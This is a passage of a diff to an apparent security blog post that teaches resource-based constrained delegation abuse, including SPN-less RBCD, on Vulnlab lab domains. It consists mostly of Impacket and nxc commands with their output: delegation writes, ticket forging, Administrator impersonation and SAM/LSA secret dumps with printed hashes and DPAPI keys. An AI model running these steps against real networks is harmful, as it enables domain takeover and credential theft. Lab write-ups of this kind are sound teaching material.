(2023-08-31 10:26:08+00:00)</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             PUSH\MS01$:plain_password_hex:57003e0053007a00640034007200630056004d004b002a0044003a0047004100200052006f006400550058005e007700360033005a0060007000770071006b002d002a0062006e003a0057004e00560025004b002900310021004800300071005c0047006e004d00270048006d00380020005b003000290063004e0057003f00560075003d0031004200290041006000680059002b0033003e004900450024002e0020004e00480067005d007a003f0049005400650030003f006b006900580020003100790034002400790021003c002500360079006d004a0033003600370067002f002700520054003c005b005300</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             PUSH\MS01$:aad3b435b51404eeaad3b435b51404ee:ab0442bf644de37c88190ad56cb6e59f:::</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             (Unknown User):&lt;REDCATED&gt;</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             dpapi_machinekey:0x83f7bbd4976dba3418fe397e76d9690c06ee3691</span><br><span class="line is-out">dpapi_userkey:0xe2af091346d181301ff638320e3246e49b9b637c</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             NL$KM:b696c77e178a0cdd8c39c20aa2912444a2e44dc2095946c07f95ea11cb7fcb72ec2e5a06011b26fe6da7880fa5e71fa596cde53fa0065ec1a501a1ce8c247695</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             [+] Dumped 8 LSA secrets to /home/serioton/.nxc/logs/MS01_10.10.217.5_2025-02-13_192354.secrets and /home/serioton/.nxc/logs/MS01_10.10.217.5_2025-02-13_192354.cached</span><br></pre></td></tr></table></div></figure>
-<h2 id="SPN-less-RBCD"><a href="#SPN-less-RBCD" class="headerlink" title="SPN-less RBCD"></a>SPN-less RBCD</h2><p>We can perform RBCD even if the MachineAccountQuota is set to 0. We use a normal user that has no SPN, but its password changes to one that nobody knows. Do not use the account of a real user for this.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc ldap phantom.vl -u svc_sspr -p &#x27;&lt;REDACTED&gt;&#x27; -M maq</span><br><span class="line is-out">SMB         10.10.123.78    445    DC               [*] Windows Server 2022 Build 20348 x64 (name:DC) (domain:phantom.vl) (signing:True) (SMBv1:False)</span><br><span class="line is-out">LDAP        10.10.123.78    389    DC               [+] phantom.vl\svc_sspr:&lt;REDACTED&gt;</span><br><span class="line is-out">MAQ         10.10.123.78    389    DC               [*] Getting the MachineAccountQuota</span><br><span class="line is-out">MAQ         10.10.123.78    389    DC               MachineAccountQuota: 0</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb 10.10.217.5 -u meow$ -p &#x27;Summer2024!&#x27; --delegate Administrator --lsa --sam</span>
+SMB         10.10.217.5   445    MS01             [*] Windows Server 2022 Build 20348 x64 (name:MS01) (domain:push.vl) (signing:False) (SMBv1:False)
+SMB         10.10.217.5   445    MS01             [+] push.vl\Administrator through S4U with meow$ (Pwn3d!)
+SMB         10.10.217.5   445    MS01             [*] Dumping SAM hashes
+SMB         10.10.217.5   445    MS01             Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDCATED&gt;:::
+SMB         10.10.217.5   445    MS01             Guest:501:aad3b435b51404eeaad3b435b51404ee:&lt;REDCATED&gt;:::
+SMB         10.10.217.5   445    MS01             DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:&lt;REDCATED&gt;:::
+SMB         10.10.217.5   445    MS01             WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:&lt;REDCATED&gt;:::
+SMB         10.10.217.5   445    MS01             [+] Added 4 SAM hashes to the database
+SMB         10.10.217.5   445    MS01             [+] Dumping LSA secrets
+SMB         10.10.217.5   445    MS01             PUSH.VL/Administrator:$DCC2$10240#Administrator#3347d36e92ac0b3c7f9c9fff05083e09: (2023-08-31 18:27:31+00:00)
+SMB         10.10.217.5   445    MS01             PUSH.VL/Kelly.Hill:$DCC2$10240#Kelly.Hill#b084064849c9a1acba2fd9d4e60d6029: (2023-09-02 11:17:04+00:00)
+SMB         10.10.217.5   445    MS01             PUSH.VL/sccadmin:$DCC2$10240#sccadmin#0c59b319594744abea7f2db17a2fa65c: (2023-08-31 10:26:08+00:00)
+SMB         10.10.217.5   445    MS01             PUSH\MS01$:plain_password_hex:57003e0053007a00640034007200630056004d004b002a0044003a0047004100200052006f006400550058005e007700360033005a0060007000770071006b002d002a0062006e003a0057004e00560025004b002900310021004800300071005c0047006e004d00270048006d00380020005b003000290063004e0057003f00560075003d0031004200290041006000680059002b0033003e004900450024002e0020004e00480067005d007a003f0049005400650030003f006b006900580020003100790034002400790021003c002500360079006d004a0033003600370067002f002700520054003c005b005300
+SMB         10.10.217.5   445    MS01             PUSH\MS01$:aad3b435b51404eeaad3b435b51404ee:ab0442bf644de37c88190ad56cb6e59f:::
+SMB         10.10.217.5   445    MS01             (Unknown User):&lt;REDCATED&gt;
+SMB         10.10.217.5   445    MS01             dpapi_machinekey:0x83f7bbd4976dba3418fe397e76d9690c06ee3691
+dpapi_userkey:0xe2af091346d181301ff638320e3246e49b9b637c
+SMB         10.10.217.5   445    MS01             NL$KM:b696c77e178a0cdd8c39c20aa2912444a2e44dc2095946c07f95ea11cb7fcb72ec2e5a06011b26fe6da7880fa5e71fa596cde53fa0065ec1a501a1ce8c247695
+SMB         10.10.217.5   445    MS01             [+] Dumped 8 LSA secrets to /home/serioton/.nxc/logs/MS01_10.10.217.5_2025-02-13_192354.secrets and /home/serioton/.nxc/logs/MS01_10.10.217.5_2025-02-13_192354.cached</pre></div></figure>
+<h2 id="SPN-less-RBCD"><a href="#SPN-less-RBCD" class="headerlink" title="SPN-less RBCD"></a>SPN-less RBCD</h2><p>We can perform RBCD even if the MachineAccountQuota is set to 0. The password of the user we use gets changed, so do not use the account of a real user.</p>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc ldap phantom.vl -u svc_sspr -p &#x27;&lt;REDACTED&gt;&#x27; -M maq</span>
+SMB         10.10.123.78    445    DC               [*] Windows Server 2022 Build 20348 x64 (name:DC) (domain:phantom.vl) (signing:True) (SMBv1:False)
+LDAP        10.10.123.78    389    DC               [+] phantom.vl\svc_sspr:&lt;REDACTED&gt;
+MAQ         10.10.123.78    389    DC               [*] Getting the MachineAccountQuota
+MAQ         10.10.123.78    389    DC               MachineAccountQuota: 0</pre></div></figure>
 <h3 id="Normal-RBCD"><a href="#Normal-RBCD" class="headerlink" title="Normal RBCD"></a>Normal RBCD</h3><p>Instead of passing a machine account in the <code class="nb">-delegate-from</code> option, we pass a normal user account</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>rbcd.py -delegate-from &#x27;wsilva&#x27; -delegate-to &#x27;DC$&#x27; -dc-ip &#x27;10.10.123.78&#x27; -action &#x27;write&#x27; &#x27;phantom.vl&#x27;/&#x27;wsilva&#x27;:&#x27;P@ssw0rd&#x27;  </span><br><span class="line is-out">Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation  </span><br><span class="line is-out">  </span><br><span class="line is-out">[*] Attribute msDS-AllowedToActOnBehalfOfOtherIdentity is empty  </span><br><span class="line is-out">[*] Delegation rights modified successfully!  </span><br><span class="line is-out">[*] wsilva can now impersonate users on DC$ via S4U2Proxy  </span><br><span class="line is-out">[*] Accounts allowed to act on behalf of other identity:  </span><br><span class="line is-out">[*]     wsilva       (S-1-5-21-4029599044-1972224926-2225194048-1114)</span><br></pre></td></tr></table></div></figure>
-<h3 id="Obtain-a-TGT-through-overpass-the-hash-to-use-RC4"><a href="#Obtain-a-TGT-through-overpass-the-hash-to-use-RC4" class="headerlink" title="Obtain a TGT through overpass-the-hash to use RC4"></a>Obtain a TGT through overpass-the-hash to use RC4</h3><p>Request the TGT with the NT hash of the user. With RC4 the session key has the same length as an NT hash, and we need that to set it as the hash of the user.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>getTGT.py -hashes :$(pypykatz crypto nt &#x27;P@ssw0rd&#x27;) &#x27;phantom.vl&#x27;/&#x27;wsilva&#x27;  </span><br><span class="line is-out">Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation  </span><br><span class="line is-out">  </span><br><span class="line is-out">[*] Saving ticket in wsilva.ccache</span><br></pre></td></tr></table></div></figure>
-<p>Set <code class="nb">KRB5CCNAME</code> to the path of the ticket.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>export KRB5CCNAME=wsilva.ccache</span><br></pre></td></tr></table></div></figure>
-<h3 id="Obtain-the-TGT-session-key"><a href="#Obtain-the-TGT-session-key" class="headerlink" title="Obtain the TGT session key"></a>Obtain the TGT session key</h3><p>Copy the session key from the ticket.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>describeTicket.py wsilva.ccache | grep &#x27;Ticket Session Key&#x27;  </span><br><span class="line is-out">[*] Ticket Session Key            : e826a54fce399da484eae4b39c3bc72a</span><br></pre></td></tr></table></div></figure>
-<h3 id="Change-the-controlledaccountwithoutSPN’s-NT-hash-with-the-TGT-session-key"><a href="#Change-the-controlledaccountwithoutSPN’s-NT-hash-with-the-TGT-session-key" class="headerlink" title="Change the controlledaccountwithoutSPN’s NT hash with the TGT session key"></a>Change the controlledaccountwithoutSPN’s NT hash with the TGT session key</h3><p>The S4U2self+U2U ticket is encrypted with this session key, but S4U2proxy expects the key of the user. When both are the same, the KDC accepts the ticket.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>smbpasswd.py -newhashes :e826a54fce399da484eae4b39c3bc72a &#x27;phantom.vl&#x27;/&#x27;wsilva&#x27;:&#x27;P@ssw0rd&#x27;@&#x27;DC.phantom.vl&#x27;  </span><br><span class="line is-out">Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation  </span><br><span class="line is-out">  </span><br><span class="line is-out">[*] NTLM hashes were changed successfully.</span><br></pre></td></tr></table></div></figure>
-<h3 id="Obtain-the-delegated-service-ticket-through-S4U2self-U2U-followed-by-S4U2proxy"><a href="#Obtain-the-delegated-service-ticket-through-S4U2self-U2U-followed-by-S4U2proxy" class="headerlink" title="Obtain the delegated service ticket through S4U2self+U2U, followed by S4U2proxy"></a>Obtain the delegated service ticket through S4U2self+U2U, followed by S4U2proxy</h3><p><code class="nb">-u2u</code> is needed because the user has no SPN. The result is a ticket to the DC as Administrator.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>getST.py -k -no-pass -u2u -impersonate &quot;Administrator&quot; -spn &quot;cifs/DC.phantom.vl&quot; &#x27;phantom.vl&#x27;/&#x27;wsilva&#x27;  </span><br><span class="line is-out">Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation  </span><br><span class="line is-out">  </span><br><span class="line is-out">[*] Impersonating Administrator  </span><br><span class="line is-out">[*] Requesting S4U2self+U2U  </span><br><span class="line is-out">[*] Requesting S4U2Proxy  </span><br><span class="line is-out">[*] Saving ticket in Administrator@cifs_DC.phantom.vl@PHANTOM.VL.ccache</span><br></pre></td></tr></table></div></figure>
-<h3 id="Pass-the-ticket-1"><a href="#Pass-the-ticket-1" class="headerlink" title="Pass the ticket"></a>Pass the ticket</h3><p>Load the new ticket.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>export KRB5CCNAME=Administrator@cifs_DC.phantom.vl@PHANTOM.VL.ccache</span><br></pre></td></tr></table></div></figure>
-<p>Then dump the hashes of the DC.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>secretsdump.py DC.phantom.vl -k</span><br><span class="line is-out">Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Target system bootKey: 0xa08cda6a38d423ba98b6f79cf6c7880f</span><br><span class="line is-out">[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)</span><br><span class="line is-out">Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">Guest:501:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">[-] SAM hashes extraction for user WDAGUtilityAccount failed. The account doesn&#x27;t have hash information.</span><br><span class="line is-out">[*] Dumping cached domain logon information (domain/username:hash)</span><br><span class="line is-out">[*] Dumping LSA Secrets</span><br><span class="line is-out">[*] $MACHINE.ACC</span><br><span class="line is-out">....</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>rbcd.py -delegate-from &#x27;wsilva&#x27; -delegate-to &#x27;DC$&#x27; -dc-ip &#x27;10.10.123.78&#x27; -action &#x27;write&#x27; &#x27;phantom.vl&#x27;/&#x27;wsilva&#x27;:&#x27;P@ssw0rd&#x27;  </span>
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation  
+  
+[*] Attribute msDS-AllowedToActOnBehalfOfOtherIdentity is empty  
+[*] Delegation rights modified successfully!  
+[*] wsilva can now impersonate users on DC$ via S4U2Proxy  
+[*] Accounts allowed to act on behalf of other identity:  
+[*]     wsilva       (S-1-5-21-4029599044-1972224926-2225194048-1114)</pre></div></figure>
+<h3 id="Obtain-a-TGT-through-overpass-the-hash-to-use-RC4"><a href="#Obtain-a-TGT-through-overpass-the-hash-to-use-RC4" class="headerlink" title="Obtain a TGT through overpass-the-hash to use RC4"></a>Obtain a TGT through overpass-the-hash to use RC4</h3><p>Use the NT hash of the user to get RC4</p>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>getTGT.py -hashes :$(pypykatz crypto nt &#x27;P@ssw0rd&#x27;) &#x27;phantom.vl&#x27;/&#x27;wsilva&#x27;  </span>
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation  
+  
+[*] Saving ticket in wsilva.ccache</pre></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>export KRB5CCNAME=wsilva.ccache</span></pre></div></figure>
+<h3 id="Obtain-the-TGT-session-key"><a href="#Obtain-the-TGT-session-key" class="headerlink" title="Obtain the TGT session key"></a>Obtain the TGT session key</h3><figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>describeTicket.py wsilva.ccache | grep &#x27;Ticket Session Key&#x27;  </span>
+[*] Ticket Session Key            : e826a54fce399da484eae4b39c3bc72a</pre></div></figure>
+<h3 id="Change-the-controlledaccountwithoutSPN’s-NT-hash-with-the-TGT-session-key"><a href="#Change-the-controlledaccountwithoutSPN’s-NT-hash-with-the-TGT-session-key" class="headerlink" title="Change the controlledaccountwithoutSPN’s NT hash with the TGT session key"></a>Change the controlledaccountwithoutSPN’s NT hash with the TGT session key</h3><p>S4U2proxy only accepts the ticket if both are the same.</p>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>smbpasswd.py -newhashes :e826a54fce399da484eae4b39c3bc72a &#x27;phantom.vl&#x27;/&#x27;wsilva&#x27;:&#x27;P@ssw0rd&#x27;@&#x27;DC.phantom.vl&#x27;  </span>
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation  
+  
+[*] NTLM hashes were changed successfully.</pre></div></figure>
+<h3 id="Obtain-the-delegated-service-ticket-through-S4U2self-U2U-followed-by-S4U2proxy"><a href="#Obtain-the-delegated-service-ticket-through-S4U2self-U2U-followed-by-S4U2proxy" class="headerlink" title="Obtain the delegated service ticket through S4U2self+U2U, followed by S4U2proxy"></a>Obtain the delegated service ticket through S4U2self+U2U, followed by S4U2proxy</h3><p><code class="nb">-u2u</code> is needed because the user has no SPN</p>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>getST.py -k -no-pass -u2u -impersonate &quot;Administrator&quot; -spn &quot;cifs/DC.phantom.vl&quot; &#x27;phantom.vl&#x27;/&#x27;wsilva&#x27;  </span>
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation  
+  
+[*] Impersonating Administrator  
+[*] Requesting S4U2self+U2U  
+[*] Requesting S4U2Proxy  
+[*] Saving ticket in Administrator@cifs_DC.phantom.vl@PHANTOM.VL.ccache</pre></div></figure>
+<h3 id="Pass-the-ticket-1"><a href="#Pass-the-ticket-1" class="headerlink" title="Pass the ticket"></a>Pass the ticket</h3><figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>export KRB5CCNAME=Administrator@cifs_DC.phantom.vl@PHANTOM.VL.ccache</span></pre></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>secretsdump.py DC.phantom.vl -k</span>
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
+
+[*] Target system bootKey: 0xa08cda6a38d423ba98b6f79cf6c7880f
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+[-] SAM hashes extraction for user WDAGUtilityAccount failed. The account doesn&#x27;t have hash information.
+[*] Dumping cached domain logon information (domain/username:hash)
+[*] Dumping LSA Secrets
+[*] $MACHINE.ACC
+....</pre></div></figure>
 <h2 id="Resources"><a href="#Resources" class="headerlink" title="Resources"></a>Resources</h2><ul>
 <li><a target="_blank" rel="noopener" href="https://www.thehacker.recipes/a-d/movement/kerberos/delegations/rbcd">https://www.thehacker.recipes/a-d/movement/kerberos/delegations/rbcd</a></li>
 <li><a target="_blank" rel="noopener" href="https://shenaniganslabs.io/2019/01/28/Wagging-the-Dog.html">https://shenaniganslabs.io/2019/01/28/Wagging-the-Dog.html</a></li>
@@ -219,134 +257,58 @@
 <li>Bruno</li>
 </ul>
 
-      </div>
-
-      <footer class="post-foot">
-        
-          <ul class="chips chips-lg"><li><a href="/tags/active-directory/">#active directory</a></li><li><a href="/tags/rbcd/">#rbcd</a></li><li><a href="/tags/delegation/">#delegation</a></li><li><a href="/tags/spn-less-rbcd/">#spn-less rbcd</a></li></ul>
-        
-
-        
-
-        
-          <nav class="adjacent" aria-label="More posts">
-            
-            
-              <a class="adjacent-link" href="/Phantom-Vulnlab/" rel="prev" style="--h: 272">
-                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Older</span>
-                <span class="adjacent-title">Phantom - Vulnlab</span>
-              </a>
-            
-            
-              <a class="adjacent-link is-next" href="/Windows-Privesc/" rel="next" style="--h: 205">
-                <span class="adjacent-dir">Newer <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
-                <span class="adjacent-title">Windows Privilege Escalation</span>
-              </a>
-            
-          </nav>
-        
-
-        
-          <section class="related">
-            <h2 class="section-label">Keep reading</h2>
-            <div class="related-grid">
-              
-                <a class="related-card" href="/Phantom-Vulnlab/" style="--h: 272">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/phantom-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Phantom - Vulnlab</span>
-                  <time datetime="2024-07-14T10:32:45.000Z">Jul 14, 2024</time>
-                </a>
-              
-                <a class="related-card" href="/Abusing-Unconstrained-Delegation/" style="--h: 244">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/abusing-unconstrained-delegation-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Abusing Unconstrained Delegation</span>
-                  <time datetime="2025-01-31T17:58:46.000Z">Jan 31, 2025</time>
-                </a>
-              
-                <a class="related-card" href="/AKTIVKATALOG-2-Hack-lu-CTF-2025/" style="--h: 295">
-                  <span class="related-cover">
-
-
